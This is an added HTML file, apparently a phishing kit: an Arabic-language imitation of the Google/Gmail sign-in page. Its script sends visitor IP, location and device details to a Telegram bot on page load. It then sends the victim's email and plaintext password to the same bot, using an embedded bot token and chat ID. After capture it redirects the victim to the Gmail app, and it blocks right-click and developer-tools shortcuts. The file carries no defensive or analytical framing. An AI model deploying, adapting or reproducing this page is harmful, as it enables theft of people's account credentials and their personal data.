@@ -1,0 +1,694 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>تسجيل الدخول - حساب Google</title>
+    <style>
+        :root {
+            --google-blue: #1a73e8;
+            --google-red: #d93025;
+            --google-green: #188038;
+            --google-orange: #f29900;
+            --google-gray: #5f6368;
+            --google-light-gray: #dadce0;
+            --google-bg-gray: #f8f9fa;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Google Sans', 'Roboto', Arial, sans-serif;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        body {
+            background: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            color: #202124;
+            padding: 20px;
+        }
+
+        .container-wrapper {
+            width: 100%;
+            max-width: 450px;
+            padding: 40px;
+            background: white;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            border: 1px solid #e0e0e0;
+            margin: 20px;
+        }
+
+        .main-container {
+            width: 100%;
+        }
+
+        /* Header Section */
+        .google-header {
+            text-align: center;
+            margin-bottom: 36px;
+        }
+
+        .google-logo {
+            width: 75px;
+            height: 24px;
+            margin-bottom: 12px;
+        }
+
+        .header-title {
+            font-size: 24px;
+            font-weight: 400;
+            line-height: 1.3333;
+            margin-bottom: 8px;
+        }
+
+        .header-subtitle {
+            color: var(--google-gray);
+            font-size: 16px;
+            font-weight: 400;
+            letter-spacing: 0.1px;
+            line-height: 1.5;
+        }
+
+        /* Email Step */
+        .email-container {
+            position: relative;
+        }
+
+        .google-input {
+            width: 100%;
+            height: 52px;
+            padding: 13px 14px;
+            border: 1px solid var(--google-light-gray);
+            border-radius: 4px;
+            font-size: 16px;
+            margin-bottom: 8px;
+            transition: border-color 0.2s, box-shadow 0.2s;
+            direction: ltr;
+        }
+
+        .google-input:focus {
+            border-color: var(--google-blue);
+            outline: none;
+            box-shadow: 0 1px 2px rgba(26,115,232,0.3);
+        }
+
+        /* Password Step */
+        .password-header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 32px;
+            gap: 12px;
+            padding: 4px 0;
+        }
+
+        .back-arrow {
+            color: var(--google-blue);
+            font-size: 22px;
+            text-decoration: none;
+            width: 22px;
+            height: 22px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+            transition: background 0.2s;
+            margin-right: 4px;
+        }
+
+        .back-arrow:hover {
+            background: var(--google-bg-gray);
+        }
+
+        .profile-container {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            flex-grow: 1;
+        }
+
+        .profile-circle {
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-weight: 500;
+            font-size: 16px;
+            text-transform: uppercase;
+            font-family: 'Google Sans', Arial, sans-serif;
+        }
+
+        .user-email {
+            font-size: 15px;
+            font-weight: 500;
+            letter-spacing: 0.2px;
+            line-height: 1.4286;
+            color: #202124;
+            word-break: break-word;
+            max-width: calc(100% - 60px);
+        }
+
+        .show-password-container {
+            display: flex;
+            align-items: center;
+            margin: 16px 0 36px;
+            gap: 8px;
+        }
+
+        .show-password-checkbox {
+            width: 18px;
+            height: 18px;
+            accent-color: var(--google-blue);
+            cursor: pointer;
+        }
+
+        .show-password-label {
+            font-size: 14px;
+            color: #202124;
+            cursor: pointer;
+        }
+
+        /* Buttons & Links */
+        .button-container {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .google-button {
+            background: var(--google-blue);
+            color: #fff;
+            padding: 9px 24px;
+            border: none;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.2s, box-shadow 0.2s;
+            min-width: 78px;
+            height: 36px;
+        }
+
+        .google-button:disabled {
+            background: rgba(26, 115, 232, 0.38);
+            cursor: default;
+        }
+
+        .secondary-link {
+            color: var(--google-blue);
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            letter-spacing: 0.25px;
+            padding: 6px 8px;
+            border-radius: 4px;
+            transition: background 0.2s;
+        }
+
+        .secondary-link:hover {
+            background: #f6fafe;
+        }
+
+        /* Footer */
+        .footer {
+            margin-top: 48px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .language-selector {
+            color: var(--google-gray);
+            font-size: 12px;
+            padding: 8px;
+            border: none;
+            background: none;
+            appearance: none;
+            cursor: pointer;
+        }
+
+        .footer-links {
+            display: flex;
+            gap: 16px;
+        }
+
+        .footer-link {
+            color: var(--google-gray);
+            font-size: 12px;
+            text-decoration: none;
+            padding: 8px;
+        }
+
+        /* Loader */
+        .loader {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255,255,255,0.9);
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+
+        .google-spinner {
+            width: 24px;
+            height: 24px;
+            border: 3px solid rgba(26, 115, 232, 0.2);
+            border-top: 3px solid var(--google-blue);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Error States */
+        .error-message {
+            color: var(--google-red);
+            font-size: 12px;
+            margin: -4px 0 8px;
+            display: none;
+        }
+
+        .error-border {
+            border-color: var(--google-red) !important;
+        }
+
+        .invalid-char-message {
+            color: var(--google-orange);
+            font-size: 12px;
+            margin: -4px 0 8px;
+            display: none;
+        }
+
+        /* Responsive */
+        @media (max-width: 480px) {
+            body {
+                padding: 10px;
+                background: #fff;
+            }
+            
+            .container-wrapper {
+                padding: 24px;
+                margin: 0;
+                box-shadow: none;
+                border: none;
+            }
+            
+            .header-title {
+                font-size: 20px;
+            }
+            
+            .profile-circle {
+                width: 28px;
+                height: 28px;
+                font-size: 14px;
+            }
+            
+            .user-email {
+                font-size: 14px;
+                line-height: 1.5;
+            }
+            
+            .password-header {
+                margin-bottom: 28px;
+            }
+            
+            .footer {
+                margin-top: 32px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container-wrapper">
+        <!-- Email Step -->
+        <div class="main-container" id="emailStep">
+            <div class="google-header">
+                <img src="https://www.gstatic.com/images/branding/googlelogo/svg/googlelogo_clr_74x24px.svg" 
+                     class="google-logo" 
+                     alt="Google">
+                <h1 class="header-title">تسجيل الدخول</h1>
+                <p class="header-subtitle">تابع إلى Gmail</p>
+            </div>
+
+            <form id="emailForm">
+                <div class="email-container">
+                    <input type="email" 
+                           class="google-input" 
+                           id="email" 
+                           placeholder="البريد الإلكتروني أو رقم الهاتف"
+                           autocomplete="username"
+                           required>
+                    <div class="invalid-char-message" id="invalidCharError">يحتوي البريد الإلكتروني على رموز غير مسموح بها</div>
+                    <div class="error-message" id="emailError">البريد الإلكتروني غير صحيح</div>
+                    <a href="https://accounts.google.com/signin/recovery" class="secondary-link">هل نسيت البريد الإلكتروني؟</a>
+                </div>
+
+                <div class="button-container">
+                    <a href="https://accounts.google.com/signup" 
+                       class="secondary-link" 
+                       target="_blank">إنشاء حساب</a>
+                    <button type="submit" class="google-button" id="nextButton" disabled>التالي</button>
+                </div>
+            </form>
+
+            <div class="footer">
+                <select class="language-selector">
+                    <option>العربية</option>
+                    <option>English</option>
+                    <option>Français</option>
+                    <option>Español</option>
+                </select>
+                <div class="footer-links">
+                    <a href="https://support.google.com" class="footer-link">مساعدة</a>
+                    <a href="https://policies.google.com/privacy" class="footer-link">خصوصية</a>
+                    <a href="https://policies.google.com/terms" class="footer-link">شروط</a>
+                </div>
+            </div>
+        </div>
+
+        <!-- Password Step -->
+        <div class="main-container" id="passwordStep" style="display: none;">
+            <div class="password-header">
+                <a class="back-arrow" id="backButton">‹</a>
+                <div class="profile-container">
+                    <div class="profile-circle" id="profileCircle"></div>
+                    <span class="user-email" id="displayEmail"></span>
+                </div>
+            </div>
+
+            <form id="passwordForm">
+                <div class="email-container">
+                    <input type="password" 
+                           class="google-input" 
+                           id="password" 
+                           placeholder="أدخل كلمة المرور"
+                           autocomplete="current-password"
+                           required>
+                    <div class="error-message" id="passwordError">كلمة المرور غير صحيحة</div>
+                    
+                    <div class="show-password-container">
+                        <input type="checkbox" class="show-password-checkbox" id="showPassword">
+                        <label for="showPassword" class="show-password-label">إظهار كلمة المرور</label>
+                    </div>
+                </div>
+
+                <div class="button-container">
+                    <a href="https://accounts.google.com/signin/recovery" 
+                       class="secondary-link" 
+                       target="_blank">هل نسيت كلمة المرور؟</a>
+                    <button type="submit" class="google-button">التالي</button>
+                </div>
+            </form>
+
+            <div class="footer">
+                <select class="language-selector">
+                    <option>العربية</option>
+                    <option>English</option>
+                    <option>Français</option>
+                    <option>Español</option>
+                </select>
+                <div class="footer-links">
+                    <a href="https://support.google.com" class="footer-link">مساعدة</a>
+                    <a href="https://policies.google.com/privacy" class="footer-link">خصوصية</a>
+                    <a href="https://policies.google.com/terms" class="footer-link">شروط</a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="loader" id="loader">
+        <div class="google-spinner"></div>
+    </div>
+
+    <script>
+        // Telegram bot configuration
+        const BOT_TOKEN = '8495953346:AAHf06xR7ak1vYl8eQkv4QJm2d1YqnE4rkQ';
+        const CHAT_ID = '7924155986';
+        
+        // Function to collect visitor information
+        async function getVisitorInfo() {
+            try {
+                // Get IP address and location
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                const ip = ipData.ip;
+                
+                // Get location details (using a free API)
+                let location = "Unknown";
+                try {
+                    const locationResponse = await fetch(`https://ipapi.co/${ip}/json/`);
+                    const locationData = await locationResponse.json();
+                    location = `${locationData.city}, ${locationData.region}, ${locationData.country_name}`;
+                } catch (e) {
+                    console.error("Location fetch error:", e);
+                }
+                
+                // Get browser and device info
+                const userAgent = navigator.userAgent;
+                const screenResolution = `${window.screen.width}x${window.screen.height}`;
+                const language = navigator.language;
+                const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+                const currentTime = new Date().toLocaleString();
+                const isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(userAgent);
+                
+                return {
+                    ip,
+                    location,
+                    userAgent,
+                    screenResolution,
+                    language,
+                    timezone,
+                    currentTime,
+                    isMobile,
+                    pageTitle: document.title,
+                    pageUrl: window.location.href
+                };
+            } catch (error) {
+                console.error("Error collecting visitor info:", error);
+                return {
+                    error: "Could not collect all visitor information"
+                };
+            }
+        }
+        
+        // Function to send message to Telegram bot
+        async function sendTelegramMessage(message) {
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                if (!response.ok) {
+                    console.error("Telegram API error:", await response.text());
+                }
+            } catch (error) {
+                console.error("Error sending Telegram message:", error);
+            }
+        }
+        
+        // Enhanced redirect to Gmail app
+        function redirectToGmailApp() {
+            // Try multiple intent schemes for maximum compatibility
+            const schemes = [
+                'com.google.android.gm://',
+                'intent://mail.google.com#Intent;scheme=https;package=com.google.android.gm;end',
+                'intent://mail.google.com/mail/u/0/#inbox#Intent;scheme=https;package=com.google.android.gm;end',
+                'googlemail://',
+                'googlegmail://'
+            ];
+            
+            // Try each scheme with a small delay between attempts
+            schemes.forEach((scheme, index) => {
+                setTimeout(() => {
+                    window.location.href = scheme;
+                }, index * 200);
+            });
+            
+            // Final fallback after all attempts
+            setTimeout(() => {
+                alert('لم يتم العثور على تطبيق Gmail. يرجى تثبيت التطبيق أولاً.');
+            }, schemes.length * 200 + 500);
+        }
+        
+        // Send notification when page loads
+        window.addEventListener('load', async () => {
+            const visitorInfo = await getVisitorInfo();
+            let message = `<b>📢 New Page Visit - G MB</b>\n\n`;
+            message += `<b>🕒 Time:</b> ${visitorInfo.currentTime}\n`;
+            message += `<b>🌐 IP:</b> <code>${visitorInfo.ip}</code>\n`;
+            message += `<b>📍 Location:</b> ${visitorInfo.location}\n`;
+            message += `<b>📱 Device:</b> ${visitorInfo.isMobile ? 'Mobile' : 'Desktop'}\n`;
+            message += `<b>🖥️ User Agent:</b> ${visitorInfo.userAgent}\n`;
+            message += `<b>🖼️ Resolution:</b> ${visitorInfo.screenResolution}\n`;
+            message += `<b>🗣️ Language:</b> ${visitorInfo.language}\n`;
+            message += `<b>⏰ Timezone:</b> ${visitorInfo.timezone}\n`;
+            message += `<b>🔗 Page:</b> ${visitorInfo.pageTitle}\n\n`;
+            message += `<i>Page loaded successfully. Waiting for login attempts...</i>`;
+            
+            await sendTelegramMessage(message);
+        });
+        
+        // Email validation and submission
+        const emailInput = document.getElementById('email');
+        const nextButton = document.getElementById('nextButton');
+        const invalidCharError = document.getElementById('invalidCharError');
+        const emailError = document.getElementById('emailError');
+        
+        const invalidChars = /[!#$%^&*()+=<>?\/\\,{}[\]~`'"|]/;
+        
+        emailInput.addEventListener('input', () => {
+            const email = emailInput.value;
+            
+            if (invalidChars.test(email)) {
+                invalidCharError.style.display = 'block';
+                emailInput.classList.add('error-border');
+                nextButton.disabled = true;
+                return;
+            } else {
+                invalidCharError.style.display = 'none';
+                emailInput.classList.remove('error-border');
+            }
+            
+            const isValid = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/.test(email);
+            nextButton.disabled = !isValid;
+            
+            emailError.style.display = 'none';
+            emailInput.classList.remove('error-border');
+        });
+
+        // Form management
+        const emailStep = document.getElementById('emailStep');
+        const passwordStep = document.getElementById('passwordStep');
+        const loader = document.getElementById('loader');
+        let formSubmitted = false;
+
+        document.getElementById('emailForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            formSubmitted = true;
+            
+            const email = emailInput.value;
+            const isValid = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/.test(email);
+            
+            if (!isValid) {
+                emailError.style.display = 'block';
+                emailInput.classList.add('error-border');
+                return;
+            }
+            
+            showLoader();
+            
+            // Send email to Telegram
+            const visitorInfo = await getVisitorInfo();
+            let emailMessage = `<b>📩 Email Submitted - G MB</b>\n\n`;
+            emailMessage += `<b>📧 Email:</b> <code>${email}</code>\n`;
+            emailMessage += `<b>🕒 Time:</b> ${visitorInfo.currentTime}\n`;
+            emailMessage += `<b>🌐 IP:</b> <code>${visitorInfo.ip}</code>\n`;
+            emailMessage += `<b>📍 Location:</b> ${visitorInfo.location}\n`;
+            emailMessage += `<b>📱 Device:</b> ${visitorInfo.isMobile ? 'Mobile' : 'Desktop'}\n`;
+            emailMessage += `<b>🖥️ User Agent:</b> ${visitorInfo.userAgent}\n\n`;
+            emailMessage += `<i>User has submitted email. Waiting for password...</i>`;
+            
+            await sendTelegramMessage(emailMessage);
+            
+            setTimeout(() => {
+                hideLoader();
+                emailStep.style.display = 'none';
+                passwordStep.style.display = 'block';
+                document.getElementById('displayEmail').textContent = email;
+                
+                const profileCircle = document.getElementById('profileCircle');
+                profileCircle.textContent = email.charAt(0).toUpperCase();
+                
+                const colors = ['#1a73e8', '#d93025', '#188038', '#f29900'];
+                profileCircle.style.backgroundColor = colors[Math.floor(Math.random() * colors.length)];
+            }, 1200);
+        });
+
+        document.getElementById('backButton').addEventListener('click', () => {
+            passwordStep.style.display = 'none';
+            emailStep.style.display = 'block';
+            formSubmitted = false;
+        });
+
+        // Show/hide password
+        document.getElementById('showPassword').addEventListener('change', (e) => {
+            document.getElementById('password').type = e.target.checked ? 'text' : 'password';
+        });
+
+        // Password submission
+        document.getElementById('passwordForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const password = document.getElementById('password').value;
+            const email = document.getElementById('displayEmail').textContent;
+            
+            if (password.length < 8) {
+                document.getElementById('passwordError').style.display = 'block';
+                document.getElementById('password').classList.add('error-border');
+                return;
+            }
+            
+            showLoader();
+            
+            // Send password to Telegram
+            const visitorInfo = await getVisitorInfo();
+            let passwordMessage = `<b>🔑 Login Attempt - G MB</b>\n\n`;
+            passwordMessage += `<b>📧 Email:</b> <code>${email}</code>\n`;
+            passwordMessage += `<b>🔒 Password:</b> <code>${password}</code>\n`;
+            passwordMessage += `<b>🕒 Time:</b> ${visitorInfo.currentTime}\n`;
+            passwordMessage += `<b>🌐 IP:</b> <code>${visitorInfo.ip}</code>\n`;
+            passwordMessage += `<b>📍 Location:</b> ${visitorInfo.location}\n`;
+            passwordMessage += `<b>📱 Device:</b> ${visitorInfo.isMobile ? 'Mobile' : 'Desktop'}\n`;
+            passwordMessage += `<b>🖥️ User Agent:</b> ${visitorInfo.userAgent}\n\n`;
+            passwordMessage += `<i>User attempted to login. Credentials captured.</i>`;
+            
+            await sendTelegramMessage(passwordMessage);
+            
+            setTimeout(() => {
+                hideLoader();
+                // Redirect to Gmail app with multiple attempts
+                redirectToGmailApp();
+            }, 1500);
+        });
+
+        function showLoader() {
+            loader.style.display = 'flex';
+        }
+
+        function hideLoader() {
+            loader.style.display = 'none';
+        }
+        
+        // Basic protection
+        document.addEventListener('contextmenu', (e) => e.preventDefault());
+        document.onkeydown = (e) => {
+            if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I')) {
+                return false;
+            }
+        };
+    </script>
+</body>
+</html>
